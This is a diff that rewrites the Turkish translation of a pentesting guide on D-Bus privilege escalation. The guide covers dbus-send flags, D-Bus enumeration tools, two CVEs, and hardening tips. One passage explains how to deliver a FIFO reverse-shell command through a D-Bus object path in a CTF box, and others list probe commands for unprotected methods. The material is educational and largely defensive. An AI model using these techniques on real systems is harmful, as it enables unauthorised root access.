-- “–print-reply” etiketi, mesajımızı uygun biçimde yazdırır ve varsa yanıtları insanlar tarafından okunabilir bir biçimde alır.
-- “–dest=Dbus-Interface-Block”, D-Bus arayüzünün adresidir.
-- “–string:” – Arayüze göndermek istediğimiz mesajın türüdür. double, bytes, booleans, int ve objpath gibi çeşitli mesaj biçimleri vardır. Bunlardan “object path”, D-Bus arayüzüne bir dosya yolu göndermek istediğimizde kullanışlıdır. Bu durumda, dosya adı biçiminde arayüze bir komut iletmek için özel bir dosya (FIFO) kullanabiliriz. “string:;” – FIFO reverse shell dosyasının/komutunun konumunu belirttiğimiz object path’i yeniden çağırmak için kullanılır.
+- Message Bus, sistemlerin uygulamalar arasında kolayca iletişim kurmasını sağlayan bir yazılımdır. Message Queue ile ilişkilidir (mesajlar sırayla düzenlenir), ancak Message Bus’ta mesajlar abonelik modeliyle gönderilir ve iletim de çok hızlıdır.
+- “-system” etiketi, mesajın bir oturum mesajı değil, sistem mesajı olduğunu belirtmek için kullanılır (varsayılan olarak).
+- “–print-reply” etiketi, mesajımızı uygun biçimde yazdırmak ve yanıtları insan tarafından okunabilir bir biçimde almak için kullanılır.
+- “–dest=Dbus-Interface-Block” Dbus arayüzünün adresidir.
+- “–string:” – Arayüze göndermek istediğimiz mesajın türüdür. Mesaj göndermek için double, bytes, booleans, int ve objpath gibi çeşitli biçimler vardır. Bunlar arasında “object path”, Dbus arayüzüne bir dosyanın yolunu göndermek istediğimizde kullanışlıdır. Bu durumda, arayüze dosya adı altında bir komut iletmek için özel bir dosya (FIFO) kullanabiliriz. “string:;” – Bu, FIFO reverse shell dosyasını/komutunu yerleştirdiğimiz object path’i yeniden çağırmak içindir.
 
-_Dikkat: `htb.oouch.Block.Block` ifadesinin ilk kısmı (`htb.oouch.Block`) service object’i, son kısmı (`.Block`) ise method adını belirtir._
+_`htb.oouch.Block.Block` içinde ilk bölümün (`htb.oouch.Block`) servis nesnesine, son bölümün (`.Block`) ise metot adına karşılık geldiğini unutmayın._
 
-### C code
+### <span class="translation-source-anchor" id="c-code"></span>C kodu
 
 ```c:d-bus_server.c
 //sudo apt install pkgconf
@@ -528,14 +528,14 @@ finish:
 }
 ```
 
-## Otomatik Enumeration Yardımcıları (2023-2025)
+## <span class="translation-source-anchor" id="otomatik-enumeration-yardımcıları-2023-2025"></span><span class="translation-source-anchor" id="automated-enumeration-helpers-2023-2025"></span>Otomatik Numaralandırma Yardımcıları (2023-2025)
 
-Büyük bir D-Bus saldırı yüzeyinin `busctl`/`gdbus` ile manuel olarak enumeration işlemi kısa sürede zahmetli hâle gelir. Son birkaç yılda yayımlanan iki küçük FOSS aracı, red-team veya CTF çalışmalarında işleri hızlandırabilir:
+Geniş bir D-Bus saldırı yüzeyini `busctl`/`gdbus` ile elle numaralandırmak kısa sürede zahmetli hâle gelir. Son birkaç yılda yayımlanan iki küçük FOSS aracı, red-team veya CTF çalışmalarında bu süreci hızlandırabilir:
 
-### dbusmap ("D-Bus için Nmap")
+### <span class="translation-source-anchor" id="dbusmap-nmap-for-d-bus"></span>dbusmap ("D-Bus için Nmap")
 * Yazar: @taviso – [https://github.com/taviso/dbusmap](https://github.com/taviso/dbusmap)<sup>[[5]](#references)</sup>
-* C ile yazılmıştır; her nesne yolunu dolaşan, `Introspect` XML'ini alan ve bunu sahibi olan PID/UID ile eşleştiren tek bir statik binary'dir (<50 kB).<sup>[[5]](#references)</sup>
-* Kullanışlı seçenekler:
+* C ile yazılmıştır; her nesne yolunu dolaşan, `Introspect` XML'ini alan ve bunu sahibi olan PID/UID ile eşleyen tek bir statik ikili dosyadır (<50 kB).<sup>[[5]](#references)</sup>
+* Yararlı seçenekler:
   ```bash
   # List every service on the *system* bus and dump all callable methods
   sudo dbus-map --dump-methods
@@ -543,59 +543,59 @@ Büyük bir D-Bus saldırı yüzeyinin `busctl`/`gdbus` ile manuel olarak enumer
   # Actively probe methods/properties you can reach without Polkit prompts
   sudo dbus-map --enable-probes --null-agent --dump-methods --dump-properties
   ```
-* Araç, korunmayan well-known name'leri `!` ile işaretleyerek sahiplenebileceğiniz (ele geçirebileceğiniz) servisleri veya ayrıcalıksız bir shell'den erişilebilen method çağrılarını anında gösterir.
+* Araç, korumasız iyi bilinen adları `!` ile işaretleyerek *ele geçirebileceğiniz* (kontrolünü devralabileceğiniz) servisleri veya ayrıcalıksız bir kabuktan erişilebilen metot çağrılarını anında ortaya çıkarır.
 
 ### uptux.py
 * Yazar: @initstring – [https://github.com/initstring/uptux](https://github.com/initstring/uptux)<sup>[[6]](#references)</sup>
-* systemd unit'lerinde **ve** aşırı izin veren D-Bus policy dosyalarında (ör. `send_destination="*"`) *yazılabilir* yolları arayan, yalnızca Python kullanan bir script.<sup>[[6]](#references)</sup>
+* systemd birimlerindeki *yazılabilir* yolları **ve** aşırı izin veren D-Bus politika dosyalarını (ör. `send_destination="*"`) arayan, yalnızca Python kullanan bir betik.<sup>[[6]](#references)</sup>
 * Hızlı kullanım:
   ```bash
   python3 uptux.py -n          # run all checks but don’t write a log file
   python3 uptux.py -d          # enable verbose debug output
   ```
-* D-Bus modülü aşağıdaki dizinlerde arama yapar ve normal bir kullanıcının taklit edebileceği veya ele geçirebileceği hizmetleri vurgular:
+* D-Bus modülü aşağıdaki dizinleri tarar ve normal bir kullanıcı tarafından taklit edilebilecek veya ele geçirilebilecek hizmetleri vurgular:
   * `/etc/dbus-1/system.d/` ve `/usr/share/dbus-1/system.d/`
-  * `/etc/dbus-1/system-local.d/` (vendor geçersiz kılmaları)
+  * `/etc/dbus-1/system-local.d/` (üretici geçersiz kılmaları)
 
 ---
 
-## Dikkat Çeken D-Bus Yetki Yükseltme Açıkları (2024-2025)
+## <span class="translation-source-anchor" id="dikkat-çeken-d-bus-yetki-yükseltme-açıkları-2024-2025"></span><span class="translation-source-anchor" id="notable-d-bus-privilege-escalation-bugs-2024-2025"></span>Dikkate Değer D-Bus Ayrıcalık Yükseltme Hataları (2024-2025)
 
-Yakın zamanda yayımlanan CVE'leri takip etmek, özel kodlardaki benzer güvensiz kalıpları fark etmeye yardımcı olur. Yakın tarihli iki iyi örnek:<sup>[[2]](#references)[[3]](#references)</sup>
+Yakın zamanda yayımlanan CVE’leri takip etmek, özel kodlardaki benzer güvensiz kalıpları fark etmeye yardımcı olur. Yakın geçmişten iki iyi örnek şunlardır:<sup>[[2]](#references)[[3]](#references)</sup>
 
-| Yıl | CVE | Bileşen | Temel Neden | Saldırı açısından çıkarım |
-|------|-----|-----------|------------------|------------------|
-| 2024 | CVE-2024-45752 | `logiops` ≤ 0.3.4 (`logid`) | root olarak çalışan hizmet, ayrıcalıksız kullanıcıların yeniden yapılandırabildiği bir D-Bus arayüzünü açığa çıkardı. Bu işlemler arasında saldırganın kontrolündeki makro davranışlarının yüklenmesi de vardı. | Bir daemon system bus üzerinde **cihaz/profil/yapılandırma yönetimi** sunuyorsa, yazılabilir yapılandırmaları ve makro özelliklerini yalnızca "ayarlar" olarak değil, kod yürütme ilkelleri olarak değerlendirin. |
-| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | root olarak çalışan uyumluluk proxy'si, özgün çağıranın güvenlik bağlamını korumadan arka uç hizmetlerine istekleri iletti; bu nedenle arka uçlar proxy'yi UID 0 olarak kabul etti. | **Proxy / bridge / uyumluluk** D-Bus hizmetlerini ayrı bir hata sınıfı olarak değerlendirin: ayrıcalıklı çağrıları iletiyorlarsa, çağıranın UID/Polkit bağlamının arka uca nasıl ulaştığını doğrulayın. |
+| Yıl | CVE | Bileşen | Temel neden | Saldırı açısından çıkarım |
+|------|-----|-----------|------------|------------------|
+| 2024 | CVE-2024-45752 | `logiops` ≤ 0.3.4 (`logid`) | Root olarak çalışan hizmet, ayrıcalıksız kullanıcıların yeniden yapılandırabildiği bir D-Bus arayüzü sunuyordu; buna saldırganın kontrolündeki makro davranışını yüklemek de dahildi. | Bir daemon, sistem veri yolu üzerinde **cihaz/profil/yapılandırma yönetimi** sunuyorsa yazılabilir yapılandırmayı ve makro özelliklerini yalnızca “ayarlar” olarak değil, kod yürütme araçları olarak değerlendirin. |
+| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | Root olarak çalışan bir uyumluluk proxy’si, özgün çağıranın güvenlik bağlamını korumadan istekleri arka uç hizmetlerine iletiyordu; bu nedenle arka uçlar proxy’ye UID 0 olarak güveniyordu. | **Proxy / köprü / uyumluluk** D-Bus hizmetlerini ayrı bir hata sınıfı olarak değerlendirin: ayrıcalıklı çağrıları aktarıyorlarsa çağıranın UID/Polkit bağlamının arka uca nasıl ulaştığını doğrulayın. |
 
 Dikkat edilmesi gereken kalıplar:
-1. Hizmet **system bus üzerinde root olarak çalışır**.
-2. Ya **yetkilendirme kontrolü yoktur** ya da kontrol **yanlış özne** üzerinden yapılır.
-3. Erişilebilen yöntem eninde sonunda sistem durumunu değiştirir: paket kurulumu, kullanıcı/grup değişiklikleri, bootloader yapılandırması, cihaz profili güncellemeleri, dosya yazma veya doğrudan komut yürütme.
+1. Hizmet, **sistem veri yolu üzerinde root olarak** çalışır.
+2. Ya **hiç yetkilendirme kontrolü yoktur** ya da kontrol **yanlış özne** için yapılır.
+3. Erişilebilen metot sonunda sistem durumunu değiştirir: paket yükleme, kullanıcı/grup değişiklikleri, önyükleyici yapılandırması, cihaz profili güncellemeleri, dosya yazma veya doğrudan komut yürütme.
 
-Bir yöntemin erişilebilir olup olmadığını doğrulamak için `dbusmap --enable-probes` veya elle `busctl call` kullanın; ardından **hangi öznenin** gerçekten yetkilendirildiğini anlamak için hizmetin policy XML'ini ve Polkit eylemlerini inceleyin.
+Bir metoda erişilip erişilemediğini doğrulamak için `dbusmap --enable-probes` veya elle `busctl call` kullanın; ardından **hangi öznenin** gerçekten yetkilendirildiğini anlamak için hizmetin politika XML’ini ve Polkit eylemlerini inceleyin.
 
 ---
 
-## Güçlendirme ve Tespit İçin Hızlı Kazanımlar
+## <span class="translation-source-anchor" id="hardening--detection-quick-wins"></span>Güçlendirme ve Tespit İçin Hızlı Kazanımlar
 
-* Dünya tarafından yazılabilir veya *send/receive* erişimine açık politikaları arayın:
+* Herkes tarafından yazılabilir veya *send/receive* işlemlerine açık politikaları arayın:
   ```bash
   grep -R --color -nE '<allow (own|send_destination|receive_sender)="[^"]*"' /etc/dbus-1/system.d /usr/share/dbus-1/system.d
   ```
-* Tehlikeli yöntemler için Polkit zorunlu kılın — *root* proxy’ler bile `polkit_authority_check_authorization_sync()` işlevine kendi PID’leri yerine *çağıranın* PID’sini iletmelidir.
-* Uzun süre çalışan yardımcı süreçlerde ayrıcalıkları düşürün (bus’a bağlandıktan sonra namespace’leri değiştirmek için `sd_pid_get_owner_uid()` kullanın).
-* Bir servisi kaldıramıyorsanız en azından onu özel bir Unix grubuyla *sınırlandırın* ve XML politikasında erişimi kısıtlayın.
-* Blue-team: anomali tespiti için sistem bus’ını `busctl capture > /var/log/dbus_$(date +%F).pcapng` ile kaydedin ve Wireshark’a aktarın.
+* Tehlikeli metotlar için Polkit zorunlu olsun – *root* proxy'leri bile `polkit_authority_check_authorization_sync()` işlevine kendi PID'leri yerine *çağıranın* PID'sini iletmelidir.
+* Uzun süre çalışan yardımcı süreçlerin ayrıcalıklarını bırakın (veri yoluna bağlandıktan sonra ad alanlarını değiştirmek için `sd_pid_get_owner_uid()` kullanın).
+* Bir servisi kaldıramıyorsanız en azından kapsamını özel bir Unix grubuyla *sınırlandırın* ve XML ilkesinde erişimi kısıtlayın.
+* Savunma ekibi: anormallikleri tespit etmek için sistem veri yolu trafiğini `busctl capture > /var/log/dbus_$(date +%F).pcapng` komutuyla yakalayın ve Wireshark'a aktarın.
 
 ---
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Ubuntu Desktop’ta USBCreator D-Bus ayrıcalık yükseltmesi](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
+- [1] [Ubuntu Desktop'ta USBCreator D-Bus aracılığıyla ayrıcalık yükseltme](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
 - [2] [CVE-2024-45752: D-Bus servisi, ayrıcalığı olmayan herhangi bir kullanıcının yapılandırma yapmasına izin veriyor](https://github.com/PixlOne/logiops/issues/473)
-- [3] [dde-api-proxy: Deepin D-Bus Proxy Service’te kimlik doğrulama atlatma (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
-- [4] [D-Bus - Wikipedia](https://en.wikipedia.org/wiki/D-Bus)
+- [3] [dde-api-proxy: Deepin D-Bus Proxy Servisinde Kimlik Doğrulamayı Atlatma (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
+- [4] [D-Bus - Vikipedi](https://en.wikipedia.org/wiki/D-Bus)
 - [5] [taviso/dbusmap - "D-Bus için Nmap"](https://github.com/taviso/dbusmap)
 - [6] [initstring/uptux](https://github.com/initstring/uptux)
 - [7] [dbus.freedesktop.org - D-Bus belgeleri](http://dbus.freedesktop.org/doc/dbus-specification.html)
